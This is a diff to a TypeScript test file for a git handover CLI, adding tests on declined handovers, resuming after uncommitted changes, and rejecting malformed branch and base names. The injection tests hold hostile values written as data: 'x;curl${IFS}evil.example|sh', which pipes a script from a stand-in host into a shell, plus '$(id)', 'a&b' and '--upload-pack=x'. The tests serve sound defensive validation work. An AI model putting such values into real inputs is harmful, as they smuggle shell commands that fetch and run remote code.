@@ -179,6 +179,62 @@ test("a handover whose author cannot write is refused and hides no other; one th
   assert.match(unknown.data.warnings.join(" "), /cannot tell whether ana can write/);
 });
 
+test("a handover the user turns down never hides an earlier one, each with whose it is", (t) => {
+  const c = twoMachines(t);
+
+  c.handed();
+
+  const mine = c.comments().find((m) => m.body.startsWith("## Handover"))!;
+  const theirs = { ...mine, id: "77'; id", author: "stranger", createdAt: "2026-12-30T00:00:00Z" };
+
+  c.comments().push(theirs);
+
+  const newest = c.first.take();
+
+  assert.equal(newest.data.handover.author, "stranger");
+  assert.deepEqual(
+    newest.data.others.map((o: { id: string; author: string; byOthers: boolean }) => [o.id, o.author, o.byOthers]),
+    [[mine.id, "jroe", false]],
+  );
+
+  // One that names a branch nobody can fetch leaves the way to the other too.
+  theirs.body = theirs.body.replace(/Branch: `[^`]+`/, "Branch: `feat/gone`");
+
+  const broken = c.first.take();
+
+  assert.equal(broken.data.hash, undefined);
+  assert.equal(broken.data.others[0].id, mine.id);
+
+  const own = c.first.take({ comment: mine.id });
+
+  assert.equal(own.data.back, true);
+  assert.equal(own.data.others[0].author, "stranger");
+  assert.match(own.hint!, new RegExp(`lth work take '6' '${mine.id}' --approve`));
+  assert.equal(c.first.take({ comment: mine.id, approve: own.data.hash }).code, 0);
+  assert.equal(c.state().handedOver, undefined);
+  assert.equal(c.state().accepted.find((a: { kind: string }) => a.kind === "handover").author, "jroe");
+  assert.equal(c.second.take({ comment: "none" }).data.others.length, 2);
+});
+
+test("with changes not committed, a take that stops says to take it up again", (t) => {
+  const c = twoMachines(t);
+
+  c.handed();
+  writeFileSync(join(c.second.repo, "own.txt"), "one\n");
+  c.second.git("add", "own.txt");
+
+  const { hash } = c.second.take().data;
+  const r = c.second.take({ approve: hash });
+
+  assert.equal(r.code, 1);
+  assert.match(r.hint!, new RegExp(`lth work take '6' --approve ${hash}`));
+  assert.doesNotMatch(r.hint!, /lth work start/);
+  assert.equal(existsSync(join(c.second.dir, "state.json")), false);
+
+  c.second.git("commit", "-q", "-m", "chore: own");
+  assert.equal(c.second.take({ approve: hash }).code, 0);
+});
+
 test("the security subagent failing is said, and stops nothing", (t) => {
   const c = twoMachines(t);
 
@@ -203,6 +259,10 @@ test("a handover naming the base, another task's branch or a commit its branch l
     [/Branch: `[^`]+`/, "Branch: `main`"],
     [/Branch: `[^`]+`/, "Branch: `--upload-pack=x`"],
     [/Base: `[^`]+`/, "Base: `@{-1}`"],
+    // Names git takes, and a shell would run.
+    [/Base: `[^`]+`/, "Base: `x;curl${IFS}evil.example|sh`"],
+    [/Branch: `[^`]+`/, "Branch: `feat/$(id)`"],
+    [/Base: `[^`]+`/, "Base: `a&b`"],
     [/Commit: `[^`]+`/, `Commit: \`${"a".repeat(40)}\``],
   ] as const) {
     handover.body = body.replace(from, to);
@@ -211,6 +271,7 @@ test("a handover naming the base, another task's branch or a commit its branch l
 
     assert.equal(r.code, 3);
     assert.equal(r.data, undefined, to);
+    assert.doesNotMatch(r.hint!, /evil|\$\(|a&b/);
   }
 });
 
